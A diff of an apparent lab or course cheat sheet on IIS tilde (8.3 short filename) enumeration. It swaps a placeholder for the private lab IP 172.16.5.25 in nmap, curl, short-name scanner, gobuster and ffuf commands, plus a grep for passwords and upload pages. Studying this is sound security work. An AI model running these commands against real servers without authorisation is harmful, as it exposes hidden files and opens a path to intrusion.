@@ -23,7 +23,7 @@ Exploit the legacy Windows 8.3 short filename feature via IIS. When IIS processe
 
 ```bash
 # Identify IIS version and OS via Nmap
-nmap -sV -sC -p 80,443 <TARGET_IP>
+nmap -sV -sC -p 80,443 172.16.5.25
 # Look for: Microsoft IIS httpd 7.5 (or older) / Windows Server 2008
 ```
 
@@ -33,10 +33,10 @@ nmap -sV -sC -p 80,443 <TARGET_IP>
 ```bash
 # Test for 8.3 shortname resolution
 # Request a non-existent shortname (should return 404)
-curl -I "http://<TARGET_IP>/~a"
+curl -I "http://172.16.5.25/~a"
 
 # Request a likely existing shortname (e.g., ASPNET_CLIENT)
-curl -I "http://<TARGET_IP>/aspnet~1"
+curl -I "http://172.16.5.25/aspnet~1"
 # If it returns 400 Bad Request or 404 (but behaves differently than standard 404), the server is vulnerable.
 ```
 
@@ -89,10 +89,10 @@ curl -I "http://<TARGET_IP>/aspnet~1"
 ### EXPLOIT
 ```bash
 # Using IIS-ShortName-Scanner (Java)
-java -jar iis_shortname_scanner.jar 0 5 http://<TARGET_IP>/
+java -jar iis_shortname_scanner.jar 0 5 http://172.16.5.25/
 
 # Using Python alternative (iis_shortname_scan.py)
-python3 iis_shortname_scan.py http://<TARGET_IP>/
+python3 iis_shortname_scan.py http://172.16.5.25/
 ```
 *Expected Output:*
 ```text
@@ -128,13 +128,13 @@ grep -i '^transf' /opt/useful/SecLists/Discovery/Web-Content/directory-list-2.3-
 ### EXPLOIT
 ```bash
 # Using Gobuster
-gobuster dir -u http://<TARGET_IP>/ \
+gobuster dir -u http://172.16.5.25/ \
            -w /tmp/custom_iis_list.txt \
            -x .aspx,.asp,.txt,.pdf,.config \
            -t 50
 
 # Using ffuf (Faster)
-ffuf -u "http://<TARGET_IP>/FUZZ" \
+ffuf -u "http://172.16.5.25/FUZZ" \
      -w /tmp/custom_iis_list.txt:FUZZ \
      -ext .aspx,.asp,.txt \
      -mc 200,301,302,403
@@ -152,11 +152,11 @@ After discovering the full filename:
 
 ```bash
 # Verify access to the hidden file
-curl -I "http://<TARGET_IP>/transfer.aspx"
+curl -I "http://172.16.5.25/transfer.aspx"
 # Expected: HTTP/1.1 200 OK or 403 Forbidden (indicating it exists and is restricted)
 
 # Check for sensitive data or upload functionalities on the discovered page
-curl -s "http://<TARGET_IP>/transfer.aspx" | grep -i "upload\|password\|admin"
+curl -s "http://172.16.5.25/transfer.aspx" | grep -i "upload\|password\|admin"
 ```
 
 > [!SUCCESS]  
@@ -194,7 +194,7 @@ IIS TILDE ENUMERATION
 
 | Goal | Command / Payload |
 |---|---|
-| Identify IIS Version | `nmap -sV -p 80 <TARGET_IP>` |
+| Identify IIS Version | `nmap -sV -p 80 172.16.5.25` |
 | Automated Tilde Scan | `java -jar iis_shortname_scanner.jar 0 5 http://IP/` |
 | Generate Custom List | `egrep -ir '^prefix' /usr/share/wordlists/* \| sed 's/^[^:]*://' > list.txt` |
 | Brute Force Full Name | `gobuster dir -u http://IP/ -w list.txt -x .aspx,.asp,.config` |
